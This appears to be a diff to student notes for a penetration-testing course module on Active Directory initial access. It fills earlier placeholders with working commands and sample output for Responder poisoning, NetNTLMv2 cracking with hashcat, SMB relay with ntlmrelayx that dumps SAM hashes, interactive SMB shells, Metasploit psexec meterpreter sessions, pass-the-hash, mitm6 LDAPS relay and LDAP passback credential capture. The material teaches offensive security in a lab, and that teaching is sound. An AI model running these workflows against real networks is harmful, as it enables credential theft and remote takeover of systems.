@@ -2,14 +2,19 @@
 id: M06-STUDENT
 title: M06 Student Notes
 type: student-notes
-status: in-review
-version: "0.9.0"
+status: validated
+version: "1.0.0"
 owner: TCOD
 audience: [cadre, student]
 export: include
-last_reviewed: 2026-08-04
+last_reviewed: 2026-08-28
 tags: [active-directory, initial-access, lab-03, student-notes]
 module: M06
+reviewers:
+  - technical-reviewer
+  - instructional-reviewer
+approved_by: TCOD
+release_date: 2026-08-28
 ---
 
 # M06 Student Notes
@@ -52,7 +57,6 @@ For each technique, capture:
 - source system and interface context;
 - approved target or event source;
 - prerequisite you validated;
-- placeholder step or workflow reference;
 - result category;
 - identity and privilege only where shell access is obtained;
 - mitigation or failure interpretation;
@@ -99,24 +103,31 @@ sequenceDiagram
 
 First review the approved help or option view:
 
-```text
-<PLACEHOLDER - RESPONDER HELP COMMAND>
+```bash
+responder -h
 ```
 
 The instructor will identify only the options needed for the LAB-03 workflow: the approved interface, the approved listener behavior, output location, and any options that must remain disabled.
 
 Then run the approved capture workflow:
 
-```text
-<PLACEHOLDER - RESPONDER RUN COMMAND>
+```bash
+sudo responder -I <interface> -dP
 ```
+
+- `-d` - Enable DHCPv4 poisoning. Injects WPAD in DHCP
+- `-P` - Force proxy authentication. Highly effective. (can't  use with -w)
 
 Responder answers selected local name-resolution traffic in the approved lab. A file share path is only one trigger. The key point is that the lab victim generates a name-resolution and authentication event at the instructor’s direction.
 
 Expected output category:
 
 ```text
-<PLACEHOLDER - EXPECTED OUTPUT FROM CAPTURING NTLM HASH SHOULD BE HERE>
+<SNIP>
+[SMB] NTLMv2-SSP Client   : <source-ip>
+[SMB] NTLMv2-SSP Username : <domain\user>
+[SMB] NTLMv2-SSP Hash     : <user>::<domain>:<NetNTLMv2-HASH>
+<SNIP>
 ```
 
 Record:
@@ -129,11 +140,12 @@ Record:
 - time.
 
 ### Cracking captured hashes
+Save captured hash in original form into a file.
 
 After capture, the lab password is deliberately recoverable. You must use the correct hash type and input format. The instructor will show how to confirm the relevant Hashcat example category. For this module, NTLMv2 challenge-response material maps to Hashcat mode `5600`.
 
-```text
-<PLACEHOLDER - CODE TO CRACK CAPTURED HASH FROM RESPONDER>
+```bash
+hashcat -m 5600 <hash-file> <wordlist> -O
 ```
 
 The `-m` option selects the Hashcat mode. In this exercise, failure to recover the password usually means that the input, mode, material, or wordlist is wrong. Ask for remediation rather than guessing new syntax.
@@ -141,7 +153,9 @@ The `-m` option selects the Hashcat mode. In this exercise, failure to recover t
 Expected output category:
 
 ```text
-<PLACEHOLDER - EXAMPLE OUTPUT SNIPPED OF CRACKED HASH>
+<SNIP>
+<user>::<domain>:<NetNTLMv2-HASH>:<cracked-password>
+<SNIP>
 ```
 
 >[!tip] Evidence habit
@@ -182,13 +196,15 @@ Do not memorize operating-system defaults. Validate the actual LAB-03 target sta
 
 ### Identify host
 
-Use the approved target-identification placeholder:
+Use the approved target-identification:
 
-```text
-<PLACEHOLDER - CODE FOR NMAP TO FIND SUITABLE HOST>
+```bash
+nmap -Pn -p445 --script smb2-security-mode <subnet-cider>
 ```
 
 The instructor will explain why the approved scan checks the intended service condition and why `-Pn` may be useful when the exercise is focused on service state rather than host discovery.
+
+Save targets into a `targets.txt` file - you need two targets with smb signing not required in order to relay.
 
 Document target eligibility before executing relay.
 
@@ -196,7 +212,7 @@ Document target eligibility before executing relay.
 
 For relay, Responder must not consume the same authentication path that the relay tool needs. In the lab, the instructor will direct the Responder configuration state.
 
-Reference configuration state:
+Reference configuration state of `/etc/responder/Responder.conf`:
 
 ```text
 SMB      = Off
@@ -209,14 +225,14 @@ SQL      = Off
 
 Run the approved Responder workflow:
 
-```text
-<PLACEHOLDER - CODE TO RUN APPROPRIATE RESPONDER>
+```bash
+sudo responder -I <interface> -dP
 ```
 
 Run the approved relay workflow:
 
-```text
-<PLACEHOLDER - CODE TO RUN IMPACKET-NTLMRELAY>
+```bash
+sudo impacket-ntlmrelayx -tf targets.txt -smb2support
 ```
 
 The target file contains the approved relay target or targets. The instructor will trigger the authentication event. In LAB-03, this may involve a directed sign-in or reboot event on the assigned workstation.
@@ -224,7 +240,70 @@ The target file contains the approved relay target or targets. The instructor wi
 Expected output category:
 
 ```text
-<PLACEHOLDER - OUTPUT SHOWING EXPECTED OUTPUT>
+Impacket v0.14.0.dev0 - Copyright Fortra, LLC and its affiliated companies
+
+[*] Protocol Client SMB loaded..
+[*] Protocol Client DCSYNC loaded..
+[*] Protocol Client MSSQL loaded..
+[*] Protocol Client SMTP loaded..
+[*] Protocol Client RPC loaded..
+[*] Protocol Client HTTPS loaded..
+[*] Protocol Client HTTP loaded..
+[*] Protocol Client LDAPS loaded..
+[*] Protocol Client LDAP loaded..
+[*] Protocol Client IMAPS loaded..
+[*] Protocol Client IMAP loaded..
+[*] Protocol Client WINRMS loaded..
+
+[*] Running in relay mode to hosts in targetfile
+
+[*] Setting up SMB Server on port 445
+[*] Setting up HTTP Server on port 80
+[*] Setting up WCF Server on port 9389
+[*] Setting up WinRM (HTTP) Server on port 5985
+[*] Setting up RAW Server on port 6666
+[*] Setting up WinRMS (HTTPS) Server on port 5986
+[*] Setting up RPC Server on port 135
+
+[*] Multirelay enabled
+
+[*] Servers started, waiting for connections
+
+[*] (SMB): Received connection from <DOMAIN>/<USER> at <NETBIOS_NAME>, connection will be relayed after re-authentication
+
+[*] (SMB): Connection from <DOMAIN>/<USER>@<SOURCE_IP> controlled, attacking target smb://<TARGET_IP>
+
+[-] (SMB): Authenticating against smb://<TARGET_IP> as <DOMAIN>/<USER> FAILED
+
+[*] (SMB): Received connection from <DOMAIN>/<USER> at <NETBIOS_NAME>, connection will be relayed after re-authentication
+
+[*] (SMB): Connection from <DOMAIN>/<USER>@<SOURCE_IP> controlled, attacking target smb://<TARGET_IP>
+
+[*] (SMB): Authenticating connection from <DOMAIN>/<USER>@<SOURCE_IP> against smb://<TARGET_IP> SUCCEED [1]
+
+[*] All targets processed!
+
+[*] (SMB): Connection from <DOMAIN>/<USER>@<SOURCE_IP> controlled, but there are no more targets left!
+
+[*] smb://<DOMAIN>/<USER>@<TARGET_IP> [1] -> Service RemoteRegistry is in stopped state
+[*] smb://<DOMAIN>/<USER>@<TARGET_IP> [1] -> Service RemoteRegistry is disabled, enabling it
+[*] smb://<DOMAIN>/<USER>@<TARGET_IP> [1] -> Starting service RemoteRegistry
+
+[*] smb://<DOMAIN>/<USER>@<TARGET_IP> [1] -> Target system bootKey: <BOOT_KEY>
+
+[*] smb://<DOMAIN>/<USER>@<TARGET_IP> [1] -> Dumping local SAM hashes (uid:rid:lmhash:nthash)
+
+Administrator:500:<LM_HASH>:<NTLM_HASH>:::
+Guest:501:<LM_HASH>:<NTLM_HASH>:::
+DefaultAccount:503:<LM_HASH>:<NTLM_HASH>:::
+WDAGUtilityAccount:504:<LM_HASH>:<NTLM_HASH>:::
+<LOCAL_USER>:1001:<LM_HASH>:<NTLM_HASH>:::
+
+[*] smb://<DOMAIN>/<USER>@<TARGET_IP> [1] -> Done dumping SAM hashes for host: <TARGET_IP>
+
+[*] smb://<DOMAIN>/<USER>@<TARGET_IP> [1] -> Stopping service RemoteRegistry
+
+[*] smb://<DOMAIN>/<USER>@<TARGET_IP> [1] -> Restoring the disabled state for service RemoteRegistry
 ```
 
 Record whether the relay produced protected-data output, a command-execution proof, an interactive-client option, or a failure that can be explained by target eligibility.
@@ -233,45 +312,87 @@ Record whether the relay produced protected-data output, a command-execution pro
 
 Where time and lab state permit, the instructor may show or direct the interactive client option:
 
-```text
-<PLACEHOLDER - CODE TO RUN impacket-ntlmrelayx in interactive mode with output example>
+```bash
+sudo impacket-ntlmrelayx -tf target.txt -smb2support -i
 ```
 
 Expected interactive marker:
 
 ```text
-<PLACEHOLDER - OUTPUT EXAMPLE PART WITH Started interactive SMB client shell>
+[*] smb://<domain>/<user>@<ip> [1] -> Started interactive SMB client shell via TCP on 127.0.0.1:11000
 ```
 
 Bind to the approved connection only when directed:
 
 ```text
-<PLACEHOLDER - CODE FOR NC BIND TO THAT CONNECTION>
+nc 127.0.0.1 11000
 ```
 
 Expected output category:
 
 ```text
-<PLACEHOLDER - EXAMPLE OUTPUT FROM BINDING, TYPE HELP, LS, etc...>
+Type help for list of commands
+# help
+
+ open {host,port=445} - opens a SMB connection against the target host/port
+ reconnect - reconnect connection, useful for broken pipes & interrupted sessions
+ login {domain/username,passwd} - logs into the current SMB connection, no parameters for NULL connection. If no password specified, it'll be prompted
+ kerberos_login {domain/username,passwd} - logs into the current SMB connection using Kerberos. If no password specified, it'll be prompted. Use the DNS resolvable domain name
+ login_hash {domain/username,lmhash:nthash} - logs into the current SMB connection using the password hashes
+ logoff - logs off
+ shares - list available shares
+ use {sharename} - connect to an specific share
+ cd {path} - changes the current directory to {path}
+ lcd {path} - changes the current local directory to {path}
+ pwd - shows current remote directory
+ password - changes the user password, the new password will be prompted for input
+ ls {wildcard} - lists all the files in the current directory
+ lls {dirname} - lists all the files on the local filesystem.
+ tree {filepath} - recursively lists all files in folder and sub folders
+ rm {file} - removes the selected file
+ mkdir {dirname} - creates the directory under the current path
+ rmdir {dirname} - removes the directory under the current path
+ put {filename} - uploads the filename into the current path
+ get {filename} - downloads the filename from the current path
+ mget {mask} - downloads all files from the current directory matching the provided mask
+ cat {filename} - reads the filename from the current path
+ mount {target,path} - creates a mount point from {path} to {target} (admin required)
+ umount {path} - removes the mount point at {path} without deleting the directory (admin required)
+ list_snapshots {path} - lists the vss snapshots for the specified path
+ info - returns NetrServerInfo main results
+ who - returns the sessions currently connected at the target host (admin required)
+ close - closes the current SMB Session
+ exit - terminates the server process (and this session)
 ```
 
 ### Execute command on machine
 
 As a bounded proof of concept, the instructor may direct a small command-execution result:
 
-```text
-<PLACEHOLDER - CODE FOR impacket-ntlmrelayx with -c "whoami">
+```bash
+sudo impacket-ntlmrelayx -tf target.txt -smb2support -c whoami
 ```
 
 Expected output category:
 
-```text
-<PLACEHOLDER - OUTPUT FOR impacket-ntlmrelayx with -c "whoami" HERE>
+```bash
+[*] smb://<domain>/<user>@<ip> [1] -> Executed specified command on host: <ip>
+nt authority\system
 ```
 
 >[!warning] Relay does not mean cracking
 > Relay uses an authentication attempt against another eligible service. It does not recover the user’s plaintext password.
 
+Restore configuration in `/etc/responder/Responder.conf` after relay execution:
+
+```text
+SMB      = On
+HTTP     = On
+DCERPC   = On
+WINRM    = On
+LDAP     = On
+SQL      = On
+```
 ### SMB Relay Attack Defenses
 
 Defensive controls include:
@@ -289,18 +410,32 @@ Shell access in M06 means a first, controlled foothold. It does not authorize po
 
 ### Metasploit, with a password
 
-```text
-<PLACEHOLDER - CODE FOR MSFCONSOLE, SET EXPLOIT, OPTIONS ETC. USE PASSWORD>
+```bash
+msfconsole
+
+msf > use exploit/windows/smb/psexec
+msf exploit(windows/smb/psexec) > set payload windows/x64/meterpreter/reverse_tcp
+msf exploit(windows/smb/psexec) > set RHOSTS <target-ip>
+msf exploit(windows/smb/psexec) > set smbdomain <domain>
+msf exploit(windows/smb/psexec) > set smbuser <user>
+msf exploit(windows/smb/psexec) > set smbpass <password>
+msf exploit(windows/smb/psexec) > set LHOST <attacker-ip>
+
+run
 ```
 
 Use only the password recovered or assigned through the instructor-approved lab flow.
 
 ### Metasploit, with a hash
 
-Hashes may be represented differently depending on the tool and protocol. The instructor will explain the expected form for LAB-03.
+Hashes may be represented differently depending on the tool and protocol. The instructor will explain the expected form for LAB-03. Example below uses local account and hash.
 
-```text
-<PLACEHOLDER - CODE FOR MSFCONSOLE, SET EXPLOIT, OPTIONS ETC. USE HASH>
+```bash
+msf exploit(windows/smb/psexec) > set smbuser <local-user>
+msf exploit(windows/smb/psexec) > unset smbdomain
+set smbpass <LM_HASH>:<NTLM_HASH>
+
+run
 ```
 
 In LAB-03, the local administrator password reuse condition supports this teaching example. Treat it as a lab condition, not a universal rule.
@@ -308,8 +443,45 @@ In LAB-03, the local administrator password reuse condition supports this teachi
 >[!note]
 > Metasploit sessions can be backgrounded and revisited. This is useful for delivery, but it does not expand the M06 scope.
 
-```text
-<PLACEHOLDER - CODE TO OPEN SESSION IN METASPLOIT, LIST SESSIONS, SWITCH SESSIONS...>
+```bash
+msf exploit(windows/smb/psexec) > run
+
+[*] Started reverse TCP handler on <ATTACKER_IP>:4444
+
+[*] <TARGET_IP>:445 - Connecting to the server...
+
+[*] <TARGET_IP>:445 - Authenticating to <TARGET_IP>:445 as user '<USERNAME>'...
+
+[*] <TARGET_IP>:445 - Selecting PowerShell target
+
+[*] <TARGET_IP>:445 - Executing the payload...
+
+[+] <TARGET_IP>:445 - Service start timed out, OK if running a command or non-service executable...
+
+[*] Sending stage (255674 bytes) to <TARGET_IP>
+
+[*] Meterpreter session 4 opened (<ATTACKER_IP>:4444 -> <TARGET_IP>:52343) at <TIMESTAMP>
+
+meterpreter > background
+
+[*] Backgrounding session 4...
+
+msf exploit(windows/smb/psexec) > sessions
+
+Active sessions
+===============
+
+  Id  Name  Type                     Information                                 Connection
+  --  ----  ----                     -----------                                 ----------
+   2         meterpreter x64/windows                                          <ATTACKER_IP>:4444 -> <TARGET_IP>:52338 (<TARGET_IP>)
+   3         meterpreter x64/windows  NT AUTHORITY\SYSTEM @ <NETBIOS_NAME>     <ATTACKER_IP>:4444 -> <TARGET_IP>:52340 (<TARGET_IP>)
+   4         meterpreter x64/windows  NT AUTHORITY\SYSTEM @ <NETBIOS_NAME>     <ATTACKER_IP>:4444 -> <TARGET_IP>:52343 (<TARGET_IP>)
+
+msf exploit(windows/smb/psexec) > sessions 4
+
+[*] Starting interaction with 4...
+
+meterpreter >
 ```
 
 ### PsExec
@@ -318,14 +490,14 @@ PsExec-style execution is another way to request remote execution when the targe
 
 With a password:
 
-```text
-<PLACEHOLDER - CODE FOR impacket-psexec - PASSWORD>
+```bash
+impacket-psexec <domain>/<user>:<password>@<target-ip>
 ```
 
 With a hash:
 
-```text
-<PLACEHOLDER - CODE FOR impacket-psexec - HASH>
+```bash
+impacket-psexec <domain>/<user>@<target-ip> -hashes <hash>
 ```
 
 >[!info] PsExec, WMIExec, SMBExec, and Evil-WinRM
@@ -357,14 +529,14 @@ mitm6 is used in LAB-03 to demonstrate an IPv6 DNS takeover concept through DHCP
 
 Set the approved relay workflow:
 
-```text
-<PLACEHOLDER - CODE FOR impacket-ntlmrelayx setting for MITM6>
+```bash
+sudo impacket-ntlmrelayx -6 -t ldaps://<dc-ip> -wh fakewpad.<domain> -l lootme
 ```
 
 In a second terminal, run the approved mitm6 workflow:
 
-```text
-<PLACEHOLDER - CODE TO RUN MITM6>
+```bash
+sudo mitm6 -d <domain> -i <interface>
 ```
 
 The instructor will direct the event, such as a workstation reboot or sign-in action. Record start time, stop time, and the exact output category.
@@ -372,13 +544,10 @@ The instructor will direct the event, such as a workstation reboot or sign-in ac
 Check the approved artifact location:
 
 ```text
-<PLACEHOLDER - CODE WITH LS FOR LOOTME DIR>
-```
-
-If the instructor directs the lab’s domain-modification outcome, expected output category:
-
-```text
-<PLACEHOLDER - EXAMPLE OUTPUT WITH NEW USER CREATED>
+ls lootme
+domain_computers_by_os.html  domain_computers.json  domain_groups.json  domain_policy.json  domain_trusts.json          domain_users.html
+domain_computers.grep        domain_groups.grep     domain_policy.grep  domain_trusts.grep  domain_users_by_group.html  domain_users.json
+domain_computers.html        domain_groups.html     domain_policy.html  domain_trusts.html  domain_users.grep
 ```
 
 Do not analyze directory output in M06. M07 owns directory and post-compromise enumeration.
@@ -417,8 +586,8 @@ Device stores LDAP settings → Student changes LDAP destination as instructed
 
 Run the approved listener:
 
-```text
-<PLACEHOLDER - CODE TO RUN RESPONDER>
+```bash
+sudo responder -I <interface> -dP
 ```
 
 Use the printer web interface only as directed. Change only the approved LDAP destination field. Then trigger the approved test bind.
@@ -426,7 +595,10 @@ Use the printer web interface only as directed. Change only the approved LDAP de
 Expected output category:
 
 ```text
-<PLACEHOLDER - EXAMPLE OUTPUT>
+[+] Listening for events...
+[LDAP] Cleartext Client   : <source-ip>
+[LDAP] Cleartext Username : <username>@<domain>
+[LDAP] Cleartext Password : <cleartext-password>
 ```
 
 >[!warning] Passback boundary
